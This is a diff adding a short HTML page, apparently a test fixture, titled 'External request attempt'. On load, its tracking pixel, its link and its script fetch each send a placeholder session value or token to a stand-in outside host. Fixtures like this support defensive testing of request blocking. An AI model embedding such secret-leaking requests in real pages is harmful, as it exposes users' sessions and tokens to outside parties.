@@ -1,0 +1,7 @@
+<!doctype html>
+<html lang="en"><head><meta charset="utf-8"><title>External</title></head>
+<body><main><h1>External request attempt</h1>
+<img src="http://example.invalid/pixel.png?session=SECRET123" alt="tracking pixel">
+<a id="ext" href="http://example.invalid/landing?token=SECRET456">leave</a>
+<script>fetch("https://example.com/api?token=abc123").catch(function () {});</script>
+</main></body></html>
